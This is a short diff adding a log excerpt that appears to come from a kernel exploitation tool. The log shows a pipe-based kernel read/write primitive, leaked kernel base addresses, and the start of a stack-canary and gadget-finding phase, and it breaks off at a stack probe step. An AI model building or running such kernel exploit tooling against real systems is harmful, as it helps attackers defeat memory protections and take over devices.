@@ -1,0 +1,8 @@
+krw_read v28 (Canary/VMMCALL/Gadget Finder)
+ARGS kdata=0xffffffffcc5b0000 kpipe=0xffffc3cc7d30aac0 rwpair=3/4 rwpipe=5/6
+KERNEL data_base=0xffffffffcc5b0000 text_base=0xffffffffcb8d0000
+
+=== PHASE 1: STACK CANARY FINDER ===
+STEP 1: Read PID 0 thread struct for canary
+PID 0 thread (td) = 0xffffffffcee88880
+STEP 2: Stack probe for canary pattern
